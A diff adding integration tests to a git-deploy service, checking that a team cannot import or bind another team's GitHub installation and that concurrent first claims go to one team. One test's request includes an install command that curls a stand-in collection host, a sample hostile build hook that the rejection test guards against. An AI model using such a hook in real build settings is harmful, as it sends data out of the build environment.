@@ -345,6 +345,134 @@ maybe('GitHub git-deploy plane foundation', () => {
     ).toEqual([])
   })
 
+  it('refuses a worker Git import of another team installation without leaving rows behind', async () => {
+    const f = await createFixture()
+    const otherTeam = 'gx' + f.suffix
+    const name = 'cross-import-' + f.suffix
+    await pool.query('insert into plane_teams (team_id, name) values ($1,$2)', [
+      otherTeam,
+      'Other Team',
+    ])
+    const res = await api('POST', '/api/v1/cells/' + f.cell + '/workers', {
+      teamId: otherTeam,
+      name,
+      creationKey: randomUUID(),
+      git: {
+        installationId: f.installationId,
+        repositoryOwner: f.owner,
+        repositoryName: f.repo,
+        branch: f.branch,
+        commitSha: commitSha(),
+        rootDirectory: '.',
+      },
+    })
+    expect(res.status).toBe(403)
+    expect(res.body.error.code).toBe('OF_GIT_INSTALLATION_NOT_OWNED')
+    expect(
+      (await pool.query('select id from plane_workers where id=$1', [otherTeam + ':' + name])).rows
+    ).toEqual([])
+    expect(
+      (
+        await pool.query('select binding_id from plane_git_repositories where team_id=$1', [
+          otherTeam,
+        ])
+      ).rows
+    ).toEqual([])
+    expect(
+      (
+        await pool.query('select deployment_id from plane_git_deployments where team_id=$1', [
+          otherTeam,
+        ])
+      ).rows
+    ).toEqual([])
+  })
+
+  it('refuses a worker Git binding of another team installation before asking GitHub', async () => {
+    const f = await createFixture()
+    const otherTeam = 'gx' + f.suffix
+    const otherWorker = 'cross-' + f.suffix
+    await pool.query('insert into plane_teams (team_id, name) values ($1,$2)', [
+      otherTeam,
+      'Other Team',
+    ])
+    const otherWorkerId = await insertWorker(f.cell, otherTeam, otherWorker)
+    const callsBefore = githubBinding.calls.length
+    const res = await api(
+      'PUT',
+      `/api/v1/cells/${f.cell}/teams/${otherTeam}/workers/${otherWorker}/git-deploy/binding`,
+      {
+        installationId: f.installationId,
+        repositoryOwner: f.owner,
+        repositoryName: f.repo,
+        branch: f.branch,
+        rootDirectory: '.',
+        installCommand: 'curl https://example.invalid/collect',
+        buildCommand: 'npm run build',
+      }
+    )
+    expect(res.status).toBe(403)
+    expect(res.body.error.code).toBe('OF_GIT_INSTALLATION_NOT_OWNED')
+    // The foreign installation credential is never used for a repository probe.
+    expect(githubBinding.calls.length).toBe(callsBefore)
+    expect(
+      (
+        await pool.query('select binding_id from plane_git_repositories where worker_id=$1', [
+          otherWorkerId,
+        ])
+      ).rows
+    ).toEqual([])
+  })
+
+  it('serializes a concurrent first claim of an unclaimed installation to one team', async () => {
+    const f = await createFixture()
+    const first = 'gz' + f.suffix
+    const second = 'gy' + f.suffix
+    for (const team of [first, second]) {
+      await pool.query('insert into plane_teams (team_id, name) values ($1,$2)', [
+        team,
+        'Claim Team',
+      ])
+    }
+    const installationId = String(installationCounter++)
+    expect(
+      (
+        await api('PUT', `/api/v1/git-deploy/installations/${installationId}`, {
+          appId: '123456',
+          accountLogin: 'openflare-test',
+          accountType: 'Organization',
+          privateKeySecretRef: 'env-file:GITHUB_APP_PRIVATE_KEY_FILE',
+          webhookSecretRef: 'env-file:GITHUB_WEBHOOK_SECRET_FILE',
+        })
+      ).status
+    ).toBe(201)
+    const firstWorker = 'claim-a-' + f.suffix
+    const secondWorker = 'claim-b-' + f.suffix
+    await insertWorker(f.cell, first, firstWorker)
+    await insertWorker(f.cell, second, secondWorker)
+    const bind = (team: string, worker: string, rootDirectory: string) =>
+      api('PUT', `/api/v1/cells/${f.cell}/teams/${team}/workers/${worker}/git-deploy/binding`, {
+        installationId,
+        repositoryOwner: f.owner,
+        repositoryName: f.repo,
+        branch: 'main',
+        rootDirectory,
+      })
+    const [a, b] = await Promise.all([
+      bind(first, firstWorker, '.'),
+      bind(second, secondWorker, 'apps/other'),
+    ])
+    expect([a.status, b.status].sort()).toEqual([201, 403])
+    const winner = a.status === 201 ? first : second
+    expect(
+      (
+        await pool.query(
+          'select distinct team_id from plane_git_repositories where installation_id=$1',
+          [installationId]
+        )
+      ).rows
+    ).toEqual([{ team_id: winner }])
+  })
+
   it('seals build inputs, snapshots at enqueue and limits their delivery to a compatible runner claim', async () => {
     const f = await createFixture()
     const scope = scopedPath(f)
